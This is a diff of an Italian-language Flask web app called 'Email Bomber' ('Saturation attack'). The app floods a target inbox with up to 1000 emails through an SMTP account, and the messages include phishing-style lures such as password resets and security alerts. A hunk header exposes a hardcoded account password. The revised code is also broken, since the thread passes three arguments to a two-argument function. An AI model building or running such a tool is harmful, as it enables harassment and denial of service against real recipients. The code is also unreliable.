@@ -13,21 +13,16 @@ MY_PASSWORD = 'lepxfpermxmjhlfg'
 stats = {}
 
 SPAM_MESSAGES = [
-    ("Offerta esclusiva!", "Hai vinto un premio fantastico! Clicca qui per ritirarlo"),
-    ("La tua fattura", "In allegato la fattura n. " + str(random.randint(1000,9999))),
-    ("Conferma ordine", "Il tuo ordine #ORD-" + str(random.randint(100,999)) + " e stato confermato"),
-    ("Account in scadenza", "Il tuo account scade tra 24 ore! Rinnova ora"),
-    ("Nuovo messaggio", "Hai ricevuto un nuovo messaggio vocale"),
-    ("Promo Amazon", "Sconto 50% solo oggi! Offerta limitata"),
-    ("Newsletter", "Iscriviti alla nostra newsletter settimanale"),
-    ("Notifica sicurezza", "Qualcuno ha accesso dal tuo dispositivo"),
-    ("Bonus disponibile", "Hai un bonus di 50 euro da utilizzare"),
-    ("Aggiornamento", "E disponibile un nuovo aggiornamento per il tuo dispositivo"),
-    ("Concorso", "Partecipa al concorso e vinci un iPhone gratis!"),
-    ("Reminder", "Ti ricordiamo il appuntamento di domani alle 15:00"),
-    ("Survey", "Rispondi al questionario e ricevi uno sconto"),
-    ("Notifica", "Il tuo file e pronto per il download"),
-    ("Speciale", "Solo per te: offerta imperdibile con codice SPY" + str(random.randint(100,999)))
+    ("Offerta esclusiva!", "Hai vinto un premio! Clicca qui"),
+    ("Fattura n." + str(random.randint(1000,9999)), "In allegato la fattura"),
+    ("Ordine confermato", "Il tuo ordine e stato confermato"),
+    ("La tua password", "Reimposta la password qui"),
+    ("Hai una notifica", "Clicca per leggere"),
+    ("Promo!", "Sconto 50% solo oggi"),
+    ("Alertsicurezza", "Accesso sospetto dal tuo account"),
+    ("Newsletter", "Le novita della settimana"),
+    ("Concorso", "Partecipa e vinci!"),
+    ("Aggiornamento", "Il tuo account necessita verifica"),
 ]
 
 def send_email(to_email, subject, body):
@@ -38,18 +33,21 @@ def send_email(to_email, subject, body):
             server.sendmail(MY_EMAIL, to_email, msg)
         return True
     except Exception as e:
+        print(f"Errore: {e}")
         return False
 
-def bomber(target, count, interval):
-    sid = str(int(time.time()))
-    stats[sid] = {"sent": 0, "total": count, "done": False}
+def bomber(target, count):
+    sid = str(random.randint(1000, 9999))
+    stats[sid] = {'sent': 0, 'total': count, 'status': 'running'}
+    
     for i in range(count):
-        subject, body = random.choice(SPAM_MESSAGES)
-        ok = send_email(target, subject, body)
+        subj, msg = random.choice(SPAM_MESSAGES)
+        ok = send_email(target, subj, msg)
         if ok:
-            stats[sid]["sent"] += 1
-        time.sleep(interval + random.uniform(0, 0.5))
-    stats[sid]["done"] = True
+            stats[sid]['sent'] += 1
+        time.sleep(random.uniform(0.5, 1.5))
+    
+    stats[sid]['status'] = 'done'
 
 @app.route('/')
 def home():
@@ -57,105 +55,85 @@ def home():
 <html lang="it">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Email Bomber</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
 body{font-family:-apple-system,sans-serif;background:#0a0a0a;color:#fff;min-height:100vh;padding:20px}
-.header{text-align:center;padding:30px 0}
-.header h1{font-size:28px;color:#ff4444}
-.header p{color:#666;margin-top:8px}
-.card{background:#1a1a1a;border-radius:16px;padding:24px;margin:20px auto;max-width:400px;border:1px solid #333}
+.h{text-align:center;padding:30px 0}
+.h h1{font-size:28px;color:#ff4444}
+.h p{color:#666;margin-top:8px}
+.c{background:#1a1a1a;border-radius:16px;padding:24px;margin:20px auto;max-width:400px;border:1px solid #333}
 label{display:block;font-size:13px;color:#888;margin-bottom:8px}
 input,select{width:100%;padding:14px;background:#0a0a0a;border:1px solid #333;border-radius:10px;color:#fff;font-size:16px;margin-bottom:16px}
-input:focus{border-color:#ff4444;outline:none}
-.btn{width:100%;padding:16px;background:linear-gradient(135deg,#ff4444,#ff8800);border:none;border-radius:12px;color:#fff;font-size:18px;font-weight:bold;cursor:pointer}
+.btn{width:100%;padding:16px;background:#ff4444;border:none;border-radius:12px;color:#fff;font-size:18px;font-weight:bold;cursor:pointer}
 .btn:disabled{opacity:0.5}
-.progress{margin-top:20px;display:none}
-.progress.show{display:block}
-.bar{width:100%;height:8px;background:#333;border-radius:4px;overflow:hidden}
-.fill{height:100%;background:linear-gradient(135deg,#ff4444,#ff8800);transition:width 0.3s;width:0%}
-.stats{display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px;margin-top:15px}
-.stat{background:#0a0a0a;border-radius:10px;padding:12px;text-align:center}
-.stat .num{font-size:24px;font-weight:bold;color:#ff4444}
-.stat .lbl{font-size:11px;color:#666;margin-top:4px}
-.status{margin-top:15px;text-align:center;font-size:14px;color:#666}
+.st{display:none;margin-top:20px}
+.st.show{display:block}
+.bar{width:100%;height:8px;background:#333;border-radius:4px;overflow:hidden;margin-top:10px}
+.fill{height:100%;background:#ff4444;transition:width 0.3s;width:0%}
+.s{display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px;margin-top:15px}
+.si{background:#0a0a0a;border-radius:10px;padding:12px;text-align:center}
+.si .n{font-size:24px;font-weight:bold;color:#ff4444}
+.si .l{font-size:11px;color:#666;margin-top:4px}
 </style>
 </head>
 <body>
-<div class="header">
-<h1>Email Bomber</h1>
-<p>Saturation attack</p>
-</div>
-<div class="card">
-<label>Email destinatario</label>
+<div class="h"><h1>💣 Email Bomber</h1><p>Saturation attack</p></div>
+<div class="c">
+<label>📧 Email destinatario</label>
 <input type="email" id="email" placeholder="target@gmail.com">
-<label>Quantita email</label>
+<label>🔢 Quantita</label>
 <select id="count">
-<option value="50">50</option>
-<option value="100" selected>100</option>
+<option value="100">100</option>
 <option value="500">500</option>
-<option value="1000">1000</option>
+<option value="1000" selected>1000</option>
 </select>
-<label>Intervallo</label>
-<select id="interval">
-<option value="1" selected>1 secondo (veloce)</option>
-<option value="3">3 secondi</option>
-<option value="5">5 secondi</option>
-</select>
-<button class="btn" id="btn" onclick="start()">BOMBARDA</button>
-<div class="progress" id="prog">
+<button class="btn" id="btn" onclick="start()">💣 BOMBARDA</button>
+<div class="st" id="st">
+<p style="text-align:center;margin-top:15px">Invio in corso...</p>
 <div class="bar"><div class="fill" id="fill"></div></div>
-<div class="stats">
-<div class="stat"><div class="num" id="sent">0</div><div class="lbl">Inviate</div></div>
-<div class="stat"><div class="num" id="total">0</div><div class="lbl">Totali</div></div>
-<div class="stat"><div class="num" id="pct">0%</div><div class="lbl">%</div></div>
+<div class="s">
+<div class="si"><div class="n" id="sent">0</div><div class="l">Inviate</div></div>
+<div class="si"><div class="n" id="total">0</div><div class="l">Totali</div></div>
+<div class="si"><div class="n" id="pct">0%</div><div class="l">Completato</div></div>
 </div>
-<div class="status" id="status"></div>
 </div>
 </div>
 <script>
+var sid=null;
 function start(){
-var email=document.getElementById('email').value;
-if(!email){alert('Inserisci email');return}
-var count=parseInt(document.getElementById('count').value);
-var interval=parseFloat(document.getElementById('interval').value);
+var e=document.getElementById('email').value;
+var c=document.getElementById('count').value;
+if(!e)return alert('Inserisci email');
 document.getElementById('btn').disabled=true;
-document.getElementById('prog').classList.add('show');
-document.getElementById('status').textContent='Bombardamento in corso...';
-fetch('/bomb',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email:email,count:count,interval:interval})})
-.then(function(r){return r.json()})
-.then(function(d){track(d.id,count)});
+document.getElementById('st').classList.add('show');
+fetch('/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email:e,count:c})}).then(function(r){return r.json()}).then(function(d){sid=d.id;poll();});
 }
-function track(id,total){
-fetch('/status?id='+id)
-.then(function(r){return r.json()})
-.then(function(d){
+function poll(){
+if(!sid)return;
+fetch('/status?id='+sid).then(function(r){return r.json()}).then(function(d){
 document.getElementById('sent').textContent=d.sent;
-document.getElementById('total').textContent=total;
-var pct=Math.round((d.sent/total)*100);
-document.getElementById('pct').textContent=pct+'%';
-document.getElementById('fill').style.width=pct+'%';
-if(d.done){
-document.getElementById('status').textContent='Completato!';
-document.getElementById('btn').disabled=false;
-}else{
-setTimeout(function(){track(id,total)},2000);
-}
+document.getElementById('total').textContent=d.total;
+var p=Math.round(d.sent/d.total*100);
+document.getElementById('pct').textContent=p+'%';
+document.getElementById('fill').style.width=p+'%';
+if(d.status==='running')setTimeout(poll,2000);
+else{alert('Completato! '+d.sent+' email inviate');document.getElementById('btn').disabled=false;}
 });
 }
 </script>
 </body>
 </html>'''
 
-@app.route('/bomb', methods=['POST'])
-def bomb():
+@app.route('/send', methods=['POST'])
+def send():
     d = request.json
-    email = d.get('email', '')
-    count = int(d.get('count', 100))
-    interval = float(d.get('interval', 1))
-    sid = str(int(time.time()))
-    t = threading.Thread(target=bomber, args=(email, count, interval))
+    target = d.get('email', '')
+    count = int(d.get('count', 1000))
+    sid = str(random.randint(1000, 9999))
+    stats[sid] = {'sent': 0, 'total': count, 'status': 'running'}
+    t = threading.Thread(target=bomber, args=(target, count, sid))
     t.daemon = True
     t.start()
     return jsonify({'id': sid})
@@ -163,8 +141,13 @@ def bomb():
 @app.route('/status')
 def status():
     sid = request.args.get('id', '')
-    s = stats.get(sid, {'sent': 0, 'total': 0, 'done': False})
+    s = stats.get(sid, {'sent': 0, 'total': 0, 'status': 'not_found'})
     return jsonify(s)
+
+@app.route('/test')
+def test():
+    ok = send_email(MY_EMAIL, 'Test Bomber', 'Se leggi questa email funziona!')
+    return jsonify({'ok': ok, 'email': MY_EMAIL})
 
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 10000))
